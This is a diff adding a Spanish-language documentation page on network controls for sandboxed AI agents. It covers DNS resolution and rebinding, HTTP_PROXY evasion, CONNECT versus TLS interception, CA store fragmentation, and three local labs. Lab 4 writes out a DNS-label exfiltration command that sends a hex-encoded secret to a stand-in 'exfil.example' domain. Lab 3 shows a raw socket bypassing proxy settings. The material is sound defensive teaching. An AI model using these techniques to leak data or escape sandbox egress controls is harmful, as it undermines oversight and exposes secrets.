@@ -1,0 +1,174 @@
+---
+title: DNS, TLS y proxies
+description: "Capas 2 y 3 de la red en agentes: resolución DNS, túneles DNS, evasión de HTTP_PROXY, CONNECT, fragmentación de almacenes CA y laboratorios prácticos."
+---
+
+import ProxyLeaksDiagram from '../../../../components/diagrams/ProxyLeaksDiagram.astro';
+import { Aside } from '@astrojs/starlight/components';
+
+<div class="layer-meta">
+  <span>CAPAS 2 Y 3</span>
+  <span>NOMBRES, TRANSPORTE E INTERCEPTACIÓN</span>
+  <span>DNS · DoH · DNS Virtual · HTTP_PROXY · CONNECT · TLS</span>
+</div>
+
+Una vez fijada la frontera de sockets, dos detalles prácticos deciden si tu política de red aguanta tráfico real: cómo se resuelven los nombres de dominio a direcciones IP y cómo cruzan la frontera los flujos HTTP o TLS.
+
+## DNS como plano de control y canal de fuga
+
+Los cortafuegos clásicos trabajan con direcciones IP y rangos CIDR. Con agentes, las reglas por IP caducan enseguida porque las APIs de modelos (`api.anthropic.com`, `api.openai.com`, `generativelanguage.googleapis.com`), GitHub y los registros de paquetes viven detrás de CDNs compartidas cuyas IPs rotan sin parar y se mezclan con servicios ajenos.
+
+Por eso las políticas para agentes se basan en nombres de dominio, lo que coloca al DNS en medio del plano de seguridad con tres trampas habituales.
+
+### Distintos resolvedores dentro de una misma sesión
+Una sesión rara vez usa un solo resolvedor DNS. Los binarios en C, Python y `curl` pasan por `glibc` NSS (`/etc/nsswitch.conf` y `/etc/resolv.conf`, a menudo hacia `systemd-resolved` en `127.0.0.53`). Los binarios en Go usan por defecto su propio cliente DNS leyendo `/etc/resolv.conf` directamente por UDP/53. Los arneses en Node.js y Electron combinan `libuv` (`getaddrinfo`) con `c-ares`. Y los navegadores como Chromium pueden activar DNS-over-HTTPS por su cuenta, saltándose `/etc/resolv.conf` y los filtros UDP/53 locales.
+
+### Túneles DNS cuando solo se bloquea TCP
+Si un cortafuegos corta los puertos TCP 80 y 443 pero deja abierto UDP/53 hacia un resolvedor recursivo, una herramienta puede codificar secretos dentro de las etiquetas de una consulta DNS y sacarlos fuera sin abrir ni una sola conexión TCP. Lo comprobarás en local en el Laboratorio 4.
+
+### DNS rebinding (SSRF por doble resolución)
+Si un proxy o arnés resuelve un nombre una vez para comprobar que no apunta a una IP privada y luego pasa el nombre a un cliente HTTP que vuelve a resolverlo, el servidor DNS del atacante puede devolver una IP pública (`TTL=0`) en la primera consulta y `169.254.169.254` o `127.0.0.1` en la segunda. Una frontera segura resuelve el nombre fuera del sandbox, valida la IP devuelta contra rangos prohibidos (RFC1918, loopback, link-local, ULA, CGNAT, metadatos cloud) y abre conexión directamente contra esa IP ya validada sin una segunda búsqueda.
+
+### Diseños habituales de DNS en sandboxes aislados
+Cuando el sandbox no tiene ruta directa a internet, dos patrones habituales mantienen políticas por nombre sin abrir salida UDP/53:
+
+| Patrón | Cómo funciona | Compromisos |
+| :--- | :--- | :--- |
+| DNS sintético (virtual) | Un resolvedor en la frontera responde a consultas `A`/`AAAA` con IPs sintéticas de un bloque dedicado (`198.18.0.0/15` o `100::/64`) y guarda `IP sintética -> nombre`. Cuando el invitado se conecta a esa IP, la frontera emite `CONNECT nombre:puerto`. | Funciona con cualquier proxy HTTP `CONNECT` estándar y rechaza conexiones a IP literal. Por sí solo no cubre registros que no sean `A`/`AAAA` (`TXT`, `SRV`). |
+| DoH con política (RFC 8484) | La frontera reenvía `POST /dns-query` por mTLS HTTP/2 al PEP. Los nombres denegados devuelven `NXDOMAIN` con SOA de TTL cero y Extended DNS Error 15 (`Blocked`, RFC 8914); los permitidos pasan al bloque sintético. | Respeta los dominios de búsqueda de Kubernetes (`ndots:5`) y devuelve errores claros mientras corta túneles DNS a zonas no autorizadas. |
+
+## Por qué `HTTP_PROXY` por sí solo es orientativo
+
+Definir `HTTP_PROXY`, `HTTPS_PROXY` y `NO_PROXY` sigue siendo el control más extendido en equipos de desarrollo. Funciona bien con clientes HTTP cooperativos, y resulta trivial de esquivar mientras el sistema conserve una ruta por defecto.
+
+<ProxyLeaksDiagram lang="es" />
+
+Cuando se usan variables de proxy sin aislamiento en Capa 1 aparecen cuatro vías de escape frecuentes: consultas DNS directas por UDP/53, protocolos que no usan proxy HTTP (`git` por SSH en el puerto 22, controladores de bases de datos, TCP/UDP directo y HTTP/3 sobre QUIC en UDP/443), procesos hijos que borran o ignoran esas variables (incluyendo diferencias entre mayúsculas y minúsculas), y entradas de `NO_PROXY` (`localhost,127.0.0.1,.internal`) que exponen demonios locales, servicios de red interna y metadatos cloud.
+
+Existen otros enfoques de interceptación, como redirecciones transparentes con `nftables`/`TPROXY`, programas eBPF en sockets o librerías `LD_PRELOAD`, cada uno con sus propios casos límite con binarios estáticos, UDP y correlación DNS.
+
+<Aside type="tip" title="Trampa en SOCKS5: socks5:// frente a socks5h://">
+Con `socks5://`, el cliente resuelve DNS en local dentro del sandbox y manda la IP al proxy, filtrando consultas DNS y rompiendo listas blancas por nombre. Solo `socks5h://` envía el nombre de dominio al proxy para que la resolución ocurra fuera del sandbox.
+</Aside>
+
+## Protocolos estándar en frontera de proxy
+
+Cuando una frontera intercepta el tráfico de forma obligatoria, tres estándares HTTP del IETF cubren casi todo sin inventar protocolos binarios propios:
+
+- HTTP `CONNECT` (RFC 9110) abre túneles TCP a `host:puerto` sobre HTTP/1.1 o HTTP/2 multiplexado.
+- `connect-udp` (RFC 9298) y HTTP Capsules (RFC 9297) encapsulan datagramas UDP, incluido QUIC/HTTP3, bajo la misma política por nombre.
+- `Proxy-Status` (RFC 9209) devuelve motivos de rechazo estructurados (`destination_ip_prohibited`, `dns_error`, `connection_refused`) para distinguir bloqueos de política de caídas del destino.
+
+## `CONNECT` opaco frente a interceptación TLS (MITM)
+
+Una vez que el tráfico llega a un proxy externo o PEP, toca elegir entre dejar TLS intacto o terminarlo en la frontera.
+
+Con `CONNECT` opaco, el PEP ve `nombre:puerto`, el SNI de TLS, el volumen de bytes y la identidad del proceso que llama (cuando el nodo habla mTLS con el PEP). Aplica listas blancas por dominio, bloquea IPs SSRF y genera registros de auditoría por conexión sin tocar almacenes de CA ni romper binarios con fijación de certificados. A cambio, no puede leer rutas HTTP, nombres de herramientas MCP ni inyectar cabeceras de autenticación hacia el destino.
+
+Con terminación TLS (MITM en capa 7), el PEP descifra el tráfico, puede filtrar por método y ruta (por ejemplo permitir `GET /repos/*` y bloquear `POST /gists`), inspeccionar cargas útiles e inyectar credenciales reales fuera del sandbox. El coste operativo es repartir una CA propia por todos los runtimes dentro del sandbox, lidiar con clientes con pinning y elevar la criticidad del propio PEP.
+
+### Fragmentación de almacenes CA en una sola sesión
+Al activar TLS MITM, confiar en una CA corporativa no depende de un solo ajuste. Cada herramienta que lanza el agente lee un almacén distinto:
+
+| Runtime o herramienta | Almacén o variable de entorno |
+| :--- | :--- |
+| OpenSSL, `curl`, Ruby | `SSL_CERT_FILE`, `SSL_CERT_DIR`, `/etc/ssl/certs/ca-certificates.crt` |
+| Node.js y arneses Electron | `NODE_EXTRA_CA_CERTS` (ignora las raíces del sistema por defecto) |
+| Python (`requests`, `httpx`, `pip`) | `REQUESTS_CA_BUNDLE`, `PIP_CERT`, `SSL_CERT_FILE` (`certifi` trae su propio paquete) |
+| Binarios Go | Almacén del sistema operativo (sobrescribible con `SSL_CERT_FILE`) |
+| Rust (`rustls` con `webpki-roots`) | Raíces de Mozilla compiladas en el binario salvo que use `rustls-native-certs` |
+| Herramientas JVM | `-Djavax.net.ssl.trustStore=...` |
+| `git` | `http.sslCAInfo` o `GIT_SSL_CAINFO` |
+
+Cuando uno de esos runtimes rechaza la CA del proxy (lo más habitual es Node.js o `certifi` en Python), mucha gente acaba poniendo `NODE_TLS_REJECT_UNAUTHORIZED=0` o `curl -k`, desactivando sin querer la verificación TLS en toda la sesión.
+
+## Laboratorio 3: Comprueba cómo un socket directo se salta `http_proxy`
+
+En 10 segundos puedes verificar que las variables de proxy solo frenan a los clientes que quieren obedecerlas. Arranca un servidor local en `127.0.0.1:18081` y apunta `http_proxy` a un puerto muerto (`127.0.0.1:9`, el puerto discard):
+
+```bash
+python3 -m http.server 18081 --bind 127.0.0.1 >/dev/null 2>&1 &
+SRV_PID=$!
+
+echo "--- 1. Cliente cooperativo (curl) obedece http_proxy y falla ---"
+http_proxy=http://127.0.0.1:9 no_proxy= curl -sS --max-time 2 http://127.0.0.1:18081/ 2>&1 || true
+
+echo "--- 2. Socket Python directo ignora http_proxy y conecta ---"
+http_proxy=http://127.0.0.1:9 no_proxy= python3 -c '
+import socket
+s = socket.create_connection(("127.0.0.1", 18081), timeout=2)
+s.sendall(b"GET / HTTP/1.1\r\nHost: localhost\r\nConnection: close\r\n\r\n")
+print(s.recv(128).decode().splitlines()[0])
+'
+
+kill "$SRV_PID"
+```
+
+`curl` falla con `Failed to connect to 127.0.0.1 port 9`, mientras que el socket directo imprime `HTTP/1.0 200 OK` pasando de largo del proxy. (Fíjate también en que usamos `http_proxy` en minúsculas: `curl` ignora a propósito `HTTP_PROXY` en mayúsculas por la vulnerabilidad CGI HTTPoxy, un ejemplo clásico de discrepancias entre clientes.)
+
+## Laboratorio 4: Observa exfiltración por etiquetas DNS en local
+
+Puedes probar cómo el DNS transporta datos sin salir a internet montando un oyente UDP de 10 líneas en `127.0.0.1:5353` y consultándolo con `dig`:
+
+```bash
+python3 - <<'PY' &
+import socket
+s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+s.bind(("127.0.0.1", 5353))
+data, _ = s.recvfrom(512)
+# Extraer las etiquetas del QNAME a partir del byte 12
+i, labels = 12, []
+while i < len(data) and data[i] != 0:
+    n = data[i]; labels.append(data[i+1:i+1+n].decode(errors="replace")); i += 1 + n
+print("El oyente DNS capturó QNAME:", ".".join(labels), flush=True)
+PY
+DNS_PID=$!
+sleep 0.2
+
+SECRET_HEX=$(printf "top-secret-token" | od -An -tx1 | tr -d ' \n')
+dig @127.0.0.1 -p 5353 +tries=1 +time=1 "${SECRET_HEX}.exfil.example" >/dev/null 2>&1 || true
+wait "$DNS_PID"
+```
+
+El oyente imprime `746f702d7365637265742d746f6b656e.exfil.example`. Si lo decodificas con `xxd -r -p` recuperas `top-secret-token`, sin haber enviado ni un paquete HTTP.
+
+## Laboratorio 5: Provoca el desacuerdo de CA entre `curl` y Node.js
+
+Si tienes `openssl` y `node` instalados, puedes reproducir el problema típico de los proxies MITM corporativos en menos de 15 segundos. Genera un certificado autofirmado temporal en `/tmp/ca-lab`, sirve HTTPS en local y prueba `curl` y `node` definiendo solo `SSL_CERT_FILE`:
+
+```bash
+mkdir -p /tmp/ca-lab
+openssl req -x509 -newkey rsa:2048 -nodes -days 1 \
+  -keyout /tmp/ca-lab/key.pem -out /tmp/ca-lab/cert.pem \
+  -subj "/CN=127.0.0.1" -addext "subjectAltName=IP:127.0.0.1" 2>/dev/null
+
+python3 - <<'PY' &
+import ssl
+from http.server import BaseHTTPRequestHandler, HTTPServer
+class H(BaseHTTPRequestHandler):
+    def do_GET(self):
+        self.send_response(200); self.end_headers(); self.wfile.write(b"ok\n")
+    def log_message(self, *a): pass
+srv = HTTPServer(("127.0.0.1", 18443), H)
+ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+ctx.load_cert_chain("/tmp/ca-lab/cert.pem", "/tmp/ca-lab/key.pem")
+srv.socket = ctx.wrap_socket(srv.socket, server_side=True)
+srv.serve_forever()
+PY
+TLS_PID=$!
+sleep 0.3
+
+echo "--- curl con SSL_CERT_FILE (funciona) ---"
+SSL_CERT_FILE=/tmp/ca-lab/cert.pem curl -sS https://127.0.0.1:18443/
+
+echo "--- node solo con SSL_CERT_FILE (falla) ---"
+SSL_CERT_FILE=/tmp/ca-lab/cert.pem node -e 'fetch("https://127.0.0.1:18443/").then(r=>r.text()).then(console.log).catch(e=>console.log("FALLO:", e.cause?.code || e.message))'
+
+echo "--- node con NODE_EXTRA_CA_CERTS (funciona) ---"
+NODE_EXTRA_CA_CERTS=/tmp/ca-lab/cert.pem node -e 'fetch("https://127.0.0.1:18443/").then(r=>r.text()).then(console.log)'
+
+kill "$TLS_PID"
+rm -rf /tmp/ca-lab
+```
+
+`curl` responde `ok` con `SSL_CERT_FILE`, mientras que `node` falla con `DEPTH_ZERO_SELF_SIGNED_CERT` bajo la misma variable y solo funciona cuando añades `NODE_EXTRA_CA_CERTS`. Multiplica esto por `certifi` en Python, `webpki-roots` en Rust y los almacenes de Java y verás por qué un proxy MITM suele ser frágil en equipos de desarrollo con agentes.
